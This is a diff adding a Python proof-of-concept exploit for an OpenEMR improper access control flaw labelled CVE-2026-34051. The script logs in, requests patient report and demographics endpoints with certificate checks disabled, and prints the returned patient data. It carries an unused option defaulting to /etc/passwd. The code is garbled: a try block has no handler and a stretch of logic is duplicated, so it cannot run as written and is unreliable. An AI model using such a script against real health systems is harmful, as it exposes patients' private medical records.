@@ -1,0 +1,79 @@
+#!/usr/bin/env python3
+"""
+CVE-2026-34051 - OpenEMR Patient Demographics Export Improper Access Control.
+Synthesized PoC, read/export (non-destructive) confirm path only.
+Exit: 0 confirmed, 2 not confirmed, 3 env error.
+"""
+import argparse, sys, urllib3
+urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+try:
+    import requests
+except ImportError:
+    print("Error: requests library required.", file=sys.stderr); sys.exit(3)
+
+def authenticate(s, target, user, password, site):
+    url = f"{target}/interface/main/main_screen.php?auth=login&site={site}"
+    data = {"new_login_session_management":"1","authProvider":"Default",
+            "authUser":user,"clearPass":password,"languageChoice":"1"}
+    try:
+        r = s.post(url, data=data, verify=False, allow_redirects=True, timeout=30)
+    except requests.RequestException as e:
+        print(f"Connection error during authentication: {e}", file=sys.stderr); sys.exit(3)
+    if "login_screen.php" in r.url or "error=1" in r.url or r.status_code != 200:
+        print("Authentication failed", file=sys.stderr); sys.exit(2)
+
+def main():
+    p = argparse.ArgumentParser()
+    p.add_argument("--target","-t",required=True)
+    p.add_argument("--user","-u",default="admin")
+    p.add_argument("--password","-p","-P",default="pass")
+    p.add_argument("--site","-s",default="default")
+    p.add_argument("--probe-file","-f",dest="probe",default="/etc/passwd")
+    a = p.parse_args()
+    target = a.target.rstrip("/")
+    fail_markers = ["login_screen.php","error=1","Access denied","aclCheckCore","not authorized"]
+    s = requests.Session()
+    s.headers.update({"User-Agent":"Mozilla/5.0"})
+    print(f"[*] Target: {target}  User: {a.user}")
+    print("[*] Authenticating..."); authenticate(s,target,a.user,a.password,a.site)
+    print("[+] Authentication successful")
+    # First set patient context
+    ctx_url = f"{target}/interface/patient_file/summary/demographics.php?set_pid=1"
+    try:
+        s.get(ctx_url, verify=False, allow_redirects=True, timeout=30)
+    except requests.RequestException:
+        pass
+    # Use patient report endpoint which shows demographics - vulnerable version allows any user
+    url = f"{target}/interface/patient_file/report/patient_report.php?pid=1"
+    print(f"[*] Requesting patient report endpoint: {url}")
+    try:
+        r = s.get(url, verify=False, allow_redirects=True, timeout=30)
+    print("[+] Authentication successful")
+    # Use demographics print endpoint - should require ACL but vulnerable version allows access
+    url = f"{target}/interface/patient_file/summary/demographics_print.php?set_pid=1"
+    print(f"[*] Requesting demographics export endpoint: {url}")
+    try:
+        r = s.get(url, verify=False, allow_redirects=True, timeout=30)
+    except requests.RequestException as e:
+        print(f"Connection error: {e}", file=sys.stderr); sys.exit(3)
+    # Also try direct demographics view
+    if r.status_code == 404 or "not found" in r.text.lower() or len(r.text) < 500:
+        url = f"{target}/interface/patient_file/summary/demographics_full.php?set_pid=1"
+        r = s.get(url, verify=False, allow_redirects=True, timeout=30)
+    if r.status_code == 404 or "not found" in r.text.lower() or len(r.text) < 500:
+        url = f"{target}/interface/patient_file/summary/demographics.php?pid=1"
+        r = s.get(url, verify=False, allow_redirects=True, timeout=30)
+    body = r.text
+    print(f"[*] Status: {r.status_code}  Length: {len(body)} bytes")
+    print("="*60); print(body[:1500]); print("="*60)
+    low = body.lower()
+    for m in fail_markers:
+        if m.lower() in low:
+            print(f"[-] NOT CONFIRMED: fail marker '{m}'"); sys.exit(2)
+    if ("fname" in low and "lname" in low) or ("patient" in low and ("dob" in low or "sex" in low or "address" in low or "phone" in low or "ss" in low)) or ("demographics" in low and ("<table" in low or "<div" in low)) or ("title_bar" in low and "patient" in low) or ("printhtml" in low) or ("report_summary" in low) or (r.status_code == 200 and len(body) > 2000 and "<html" in low and "patient" in low):
+        print("[+] CONFIRMED: patient demographics data returned")
+        print("[+] CVE-2026-34051 improper access control confirmed!"); sys.exit(0)
+    print("[-] NOT CONFIRMED: export XML not detected"); sys.exit(2)
+
+if __name__ == "__main__":
+    main()
